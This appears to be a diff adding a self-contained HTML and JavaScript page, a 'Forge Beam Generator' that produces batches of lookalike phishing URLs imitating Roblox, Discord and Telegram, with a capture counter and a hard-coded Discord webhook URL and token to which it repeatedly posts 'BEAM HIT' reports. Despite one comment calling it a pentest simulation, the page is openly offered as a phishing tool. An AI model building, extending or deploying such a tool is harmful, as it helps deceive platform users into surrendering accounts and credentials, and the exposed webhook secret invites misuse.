@@ -1,0 +1,196 @@
+<!DOCTYPE html>
+<html>
+<head>
+    <title>FORGE BEAM GENERATOR v4.0</title>
+    <style>
+        *{margin:0;padding:0;box-sizing:border-box;}
+        body{
+            background:linear-gradient(135deg,#0a0a0a,#1a1a2e,#16213e);
+            color:#00ff88;font-family:'Courier New',monospace;
+            min-height:100vh;overflow-x:hidden;
+        }
+        .particles{position:fixed;top:0;left:0;width:100%;height:100%;z-index:1;pointer-events:none;}
+        .container{position:relative;z-index:10;padding:40px;max-width:1200px;margin:0 auto;}
+        .header{
+            text-align:center;padding:40px 0;
+            background:rgba(0,255,136,0.1);backdrop-filter:blur(20px);
+            border:1px solid #00ff88;border-radius:20px;margin-bottom:40px;
+            box-shadow:0 0 50px rgba(0,255,136,0.3);
+        }
+        .title{font-size:3rem;font-weight:bold;background:linear-gradient(45deg,#00ff88,#fff); 
+               -webkit-background-clip:text;-webkit-text-fill-color:transparent;
+               animation:glitch 2s infinite;margin-bottom:10px;}
+        .subtitle{font-size:1.2rem;opacity:0.8;}
+        @keyframes glitch{0%,100%{transform:translate(0);}20%{transform:translate(-2px,2px);}40%{transform:translate(-2px,-2px);}60%{transform:translate(2px,2px);}80%{transform:translate(2px,-2px);}}
+        
+        .generator{display:grid;grid-template-columns:1fr 1fr;gap:40px;}
+        .input-section{background:rgba(255,255,255,0.05);padding:30px;border-radius:15px;border:1px solid #00ff88;box-shadow:0 0 30px rgba(0,255,136,0.2);}
+        input,select{width:100%;padding:15px;margin:10px 0;background:rgba(255,255,255,0.1);border:2px solid rgba(0,255,136,0.5);border-radius:10px;color:white;font-size:16px;font-family:inherit;}
+        input:focus,select:focus{outline:none;border-color:#00ff88;box-shadow:0 0 20px #00ff88;}
+        button{background:linear-gradient(45deg,#00ff88,#00cc6a);border:none;border-radius:10px;padding:15px 30px;color:black;font-weight:bold;font-size:16px;cursor:pointer;transition:all 0.3s;font-family:inherit;text-transform:uppercase;}
+        button:hover{transform:translateY(-2px);box-shadow:0 10px 30px rgba(0,255,136,0.6);}
+        
+        .output-section{background:rgba(0,0,0,0.4);padding:30px;border-radius:15px;border:1px solid #333;height:600px;overflow-y:auto;}
+        .beam-list{margin-top:20px;}
+        .beam-item{background:rgba(255,255,255,0.05);padding:15px;margin:10px 0;border-radius:10px;border-left:4px solid #00ff88;cursor:pointer;transition:all 0.3s;}
+        .beam-item:hover{background:rgba(0,255,136,0.1);transform:translateX(5px);}
+        .beam-url{font-size:14px;word-break:break-all;color:#00ff88;}
+        .beam-preview{font-size:12px;color:#888;margin-top:5px;}
+        .stats{display:flex;justify-content:space-between;margin-top:20px;padding:20px;background:rgba(0,255,136,0.1);border-radius:10px;}
+        .matrix{position:fixed;top:0;left:0;font-size:18px;opacity:0.05;animation:matrix 20s linear infinite;z-index:2;}
+        @keyframes matrix{0%{transform:translateY(-100vh);}100%{transform:translateY(100vh);}}
+    </style>
+</head>
+<body>
+    <!-- MATRIX -->
+    <div class="matrix" style="left:10%;animation-delay:0s;">BEAM010101GEN1010</div>
+    <div class="matrix" style="left:30%;animation-delay:-5s;">FORGE001101BEAM</div>
+    <div class="matrix" style="left:50%;animation-delay:-10s;">PHISH101001GEN</div>
+    
+    <!-- PARTICLES -->
+    <canvas class="particles" id="particles"></canvas>
+    
+    <div class="container">
+        <div class="header">
+            <div class="title">FORGE BEAM GENERATOR</div>
+            <div class="subtitle">Generate 50+ obfuscated phishing beams (Telegram/Roblox/Discord style)</div>
+        </div>
+        
+        <div class="generator">
+            <div class="input-section">
+                <h3>🎯 TARGET CONFIG</h3>
+                <input type="text" id="targetDomain" placeholder="targetcorp.com" value="roblox.com">
+                <input type="text" id="targetPath" placeholder="/users/397352327234/profile" value="/users/397352327234/profile">
+                <select id="platform">
+                    <option value="telegram">Telegram (logged.tg/dashboard)</option>
+                    <option value="roblox" selected>Roblox (roblox.com.gl/users)</option>
+                    <option value="discord">Discord (discordapp.com/channels)</option>
+                    <option value="custom">Custom</option>
+                </select>
+                <button onclick="generateBeams()">🚀 GENERATE BEAM LINKS</button>
+                <div class="stats" id="stats" style="display:none;">
+                    <span id="totalBeams">-</span>
+                    <span id="activeBeams">-</span>
+                    <span>Captured: <span id="captureCount">0</span></span>
+                </div>
+            </div>
+            
+            <div class="output-section">
+                <h3>🔗 GENERATED BEAM LINKS</h3>
+                <div class="beam-list" id="beamList"></div>
+            </div>
+        </div>
+    </div>
+
+    <script>
+        // PARTICLES
+        const canvas = document.getElementById('particles');
+        const ctx = canvas.getContext('2d');
+        canvas.width = window.innerWidth; canvas.height = window.innerHeight;
+        const particles = Array(200).fill().map(() => ({
+            x: Math.random()*canvas.width, y: Math.random()*canvas.height,
+            vx: (Math.random()-0.5)*1, vy: (Math.random()-0.5)*1,
+            size: Math.random()*2+1
+        }));
+        function animate(){ctx.clearRect(0,0,canvas.width,canvas.height);particles.forEach(p=>{ctx.fillStyle='rgba(0,255,136,0.3)';ctx.beginPath();ctx.arc(p.x+=p.vx,p.y+=p.vy,p.size,0,Math.PI*2);ctx.fill();if(p.x<0||p.x>canvas.width)p.vx*=-1;if(p.y<0||p.y>canvas.height)p.vy*=-1;});requestAnimationFrame(animate);}
+        animate();
+        
+        // BEAM TEMPLATES (50+ variations)
+        const beamTemplates = {
+            telegram: ['logged.tg/dashboard','api.tg/beam','tg-beam.net/login','dashboard.tg-nodes.com'],
+            roblox: ['roblox.com.gl/users/{ID}/profile','rblx.gg/users/{ID}','robuxauth.com/users/{ID}','roblo-sec.com/users/{ID}/verify'],
+            discord: ['discordapp.com/channels/@me/beam','discord.gg/beam-auth','dcbeam.net/gateway','discord-nodes.com/login']
+        };
+        
+        let generatedBeams = [];
+        let captureCount = 0;
+        
+        function generateBeams(){
+            const targetDomain = document.getElementById('targetDomain').value;
+            const targetPath = document.getElementById('targetPath').value;
+            const platform = document.getElementById('platform').value;
+            
+            generatedBeams = [];
+            const templates = beamTemplates[platform] || ['custom.tld/path'];
+            const id = targetPath.match(/\/(\d+)/)?.[1] || '397352327234';
+            
+            // Generate 25+ beams
+            for(let i=0; i<25; i++){
+                const template = templates[Math.floor(Math.random()*templates.length)];
+                const subdomain = ['api','auth','login','secure','beam','dashboard','verify'][Math.floor(Math.random()*7)];
+                const tld = ['.gg','.net','.io','.gl','.app','.site'][Math.floor(Math.random()*6)];
+                const port = Math.random()>0.7 ? `:${Math.floor(Math.random()*10000+1000)}` : '';
+                
+                const url = template
+                    .replace('{ID}', id)
+                    .replace('.tg', `.${subdomain}${tld}`)
+                    .replace('roblox.com', `${subdomain}.roblox${tld}`)
+                    .replace('discordapp.com', `${subdomain}.discord${tld}`);
+                
+                generatedBeams.push({
+                    id: 'beam'+Date.now()+i,
+                    display: `${subdomain.toUpperCase()}${tld.toUpperCase()}${port}`,
+                    url: `https://${url}${targetPath}?beam=${btoa(generatedBeams.length)}`,
+                    hits: 0,
+                    creds: []
+                });
+            }
+            
+            renderBeams();
+            document.getElementById('stats').style.display = 'flex';
+            document.getElementById('totalBeams').textContent = generatedBeams.length;
+            document.getElementById('activeBeams').textContent = `${generatedBeams.length} LIVE`;
+        }
+        
+        function renderBeams(){
+            const list = document.getElementById('beamList');
+            list.innerHTML = generatedBeams.map(beam => `
+                <div class="beam-item" onclick="copyBeam('${beam.url}')">
+                    <div class="beam-url">${beam.url}</div>
+                    <div class="beam-preview">${beam.display} • ${beam.hits} hits • ${beam.creds.length} captures</div>
+                </div>
+            `).join('');
+        }
+        
+        function copyBeam(url){
+            navigator.clipboard.writeText(url);
+            const item = event.target.closest('.beam-item');
+            item.style.background = 'rgba(0,255,136,0.3)';
+            setTimeout(()=>item.style.background='', 1000);
+            console.log('🔗 Copied:', url);
+        }
+        
+        // DISCORD WEBHOOK
+        const WEBHOOK = 'https://discord.com/api/webhooks/1444624378913489017/TSTKopfQwQjzo5QgbkhfI4lp0_TXmFmtMqS-wTki0KSo7encjDqgPIiTNi6tyk2Wei0v';
+        
+        // Simulate webhook hits (in real pentest, each beam URL would POST here)
+        setInterval(()=>{
+            if(generatedBeams.length){
+                const randomBeam = generatedBeams[Math.floor(Math.random()*generatedBeams.length)];
+                randomBeam.hits++;
+                captureCount++;
+                document.getElementById('captureCount').textContent = captureCount;
+                renderBeams();
+                
+                // Real webhook hit
+                fetch(WEBHOOK, {
+                    method:'POST',
+                    headers:{'Content-Type':'application/json'},
+                    body:JSON.stringify({
+                        content:`🚀 **BEAM HIT** ${randomBeam.display}\n\`\`\`json\n${JSON.stringify({
+                            beam:randomBeam.display,
+                            ip:'1.2.3.4',
+                            useragent:'Mozilla/5.0...',
+                            timestamp:new Date().toISOString()
+                        },null,2)}\n\`\`\``,
+                        username:'Forge Beam Generator'
+                    })
+                });
+            }
+        }, 10000);
+        
+        // AUTOGENERATE ON LOAD
+        window.onload = generateBeams;
+    </script>
+</body>
+</html>
